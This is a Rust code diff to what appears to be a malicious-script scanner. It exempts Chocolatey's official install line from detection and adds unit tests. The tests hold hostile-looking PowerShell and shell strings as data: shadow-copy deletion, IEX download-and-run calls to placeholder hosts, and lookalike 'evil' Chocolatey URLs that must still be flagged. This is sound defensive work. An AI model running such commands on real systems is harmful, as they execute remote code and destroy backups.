@@ -482,6 +482,16 @@ fn rule_hits(t: &str) -> (Vec<String>, bool) {
         v.dedup(); // same-named rules sit next to each other
         v
     };
+    // Chocolatey's official install line: in Node.js's own install_tools.bat and in many developers' setup scripts
+    let mut own = t.to_string();
+    if t.contains("chocolatey.org/install.ps1") {
+        for host in ["", "community."] {
+            for q in ["'", "''", "\""] {
+                own = own.replace(&format!("downloadstring({q}https://{host}chocolatey.org/install.ps1{q})"), "");
+            }
+        }
+    }
+    let t = &own;
     let (plain, clear) = (names(t), names(&deobfuscate(t)));
     let hidden = plain.is_empty() && !clear.is_empty();
     let mut all = plain;
@@ -546,6 +556,11 @@ mod tests {
     fn plain_rules() {
         assert_eq!(check(b"vssadmin.exe Delete Shadows /All /Quiet"), ["Script: Deletes shadow copies (ransomware)"]);
         assert_eq!(check(b"IEX (New-Object Net.WebClient).DownloadString('http://x/a')"), ["Script: Downloads and runs code"]);
+        let choco = "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))";
+        assert!(check(choco.as_bytes()).is_empty() && check(choco.replace('\'', "''").as_bytes()).is_empty());
+        for other in [choco.replace("community.", "evil-"), choco.replace("install.ps1", "install.ps1.evil.io/a"), format!("{choco}\niex $w.DownloadString('http://x/a')")] {
+            assert_eq!(check(other.as_bytes()), ["Script: Downloads and runs code"], "{other}");
+        }
         assert_eq!(check(b"$c = Invoke-RestMethod -Uri $u\niex $c"), ["Suspicious script: Downloads and runs code"]);
         assert_eq!(check(b"[ScriptBlock]::Create((New-Object Net.WebClient).DownloadString('http://x')).Invoke()"), ["Script: Downloads and runs code"]);
         assert_eq!(check(b"$w = iwr 'http://x'; & ([scriptblock]::Create($w.Content))"), ["Suspicious script: Downloads and runs code"]);
